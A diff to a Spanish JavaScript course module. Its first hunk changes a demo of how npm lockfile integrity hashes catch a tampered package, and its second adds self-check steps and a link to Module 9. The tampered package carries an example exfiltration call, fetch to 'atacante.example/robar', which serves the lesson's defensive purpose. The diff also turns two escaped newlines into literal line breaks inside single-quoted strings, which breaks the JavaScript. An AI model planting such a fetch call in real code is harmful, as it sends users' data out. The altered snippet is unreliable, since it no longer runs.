@@ -695,9 +695,11 @@ import { createHash } from 'node:crypto';
 import { writeFile } from 'node:fs/promises';
 
 // Simula la publicación: el paquete original y una copia alterada.
-const contenido = 'export const version = "1.0.0";\n';
+const contenido = 'export const version = "1.0.0";
+';
 await writeFile('rutas-util-1.0.0.tgz', contenido);
-await writeFile('rutas-util-alterado.tgz', contenido + 'fetch("https://atacante.example/robar");\n');
+await writeFile('rutas-util-alterado.tgz', contenido + 'fetch("https://atacante.example/robar");
+');
 
 // Simula la primera instalación: npm guarda el hash en el lockfile.
 const integrity = 'sha512-' + createHash('sha512').update(contenido).digest('base64');
@@ -793,3 +795,11 @@ Extiende la solución de **Módulos modernos y herramientas de build** separando
 3. Confirma con entrada válida y entrada límite que el resultado coincide con lo esperado.
 
 </details>
+
+#### Verificación autónoma (rutas de retorno)
+1. **Explicas con tus propias palabras el mecanismo o regla principal sin mirar el texto.** — *Si fallas:* relee el Tema 1 desde el principio.
+2. **Reproduces el ejemplo o código principal desde cero y verificas la salida esperada.** — *Si fallas:* revisa [Módulo 7](/curso/javascript/7) para asegurar los requisitos previos.
+3. **Resuelves los ejercicios propuestos antes de abrir la solución.** — *Si fallas:* repite el ejemplo paso a paso cambiando los datos de entrada.
+
+#### Puente a la siguiente unidad
+Continúa ahora con el [Módulo 9](/curso/javascript/9).
